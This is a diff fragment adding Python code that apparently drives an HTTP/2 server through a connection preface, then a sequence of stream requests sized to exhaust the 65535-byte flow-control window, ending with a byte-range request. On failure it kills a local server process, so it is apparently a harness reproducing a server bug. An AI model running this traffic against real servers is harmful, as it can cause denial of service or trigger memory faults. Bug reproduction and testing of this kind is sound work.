@@ -1,0 +1,37 @@
+    S1=bl(RES['/'],1);st1=stat(RES['/'],1)
+    S2=bl(RES['/index.html'],1);st2=stat(RES['/index.html'],1)
+    print('BASE st1={} s1={} st2={} s2={}'.format(st1,S1,st2,S2))
+    if st1==200 and S1>0:
+        PA='/';S=S1
+    elif st2==200 and S2>0:
+        PA='/index.html';S=S2
+    elif S1>0:
+        PA='/';S=S1
+    else:
+        print('NOS');os.kill(pid,9);return
+    print('PICK pa={} S={}'.format(PA,S))
+    time.sleep(5)
+    c=C()
+    c.snd(''.join([PF,sti()]));c.rd(1.5)
+    c.snd(''.join([f(4,1,0),q(1,PA),q(3,PA)]));c.rd(2.5)
+    s1=bl(c.f,1);s3=bl(c.f,3)
+    print('T0 S1={} S3={}'.format(s1,s3))
+    if s1<=0:print('NOS1');c.cls();os.kill(pid,9);return
+    S=s1
+    r=65535-2*S
+    if r<0:print('BIG');c.cls();os.kill(pid,9);return
+    m=r//S
+    rem=r-m*S
+    if rem==0:
+        m=m-1;rem=S
+    print('EXH m={} rem={}'.format(m,rem))
+    si=5
+    td=m
+    while td>0:
+        k=min(90,td)
+        c.snd(''.join(q(si+2*i,PA) for i in range(k)))
+        si=si+2*k;td=td-k
+        c.rd(1.5)
+    c.snd(q(si,PA,rng('bytes=0-{}'.format(rem-1))));si=si+2
+    c.rd(2.0)
+    print('EXHDONE si={}'.format(si))
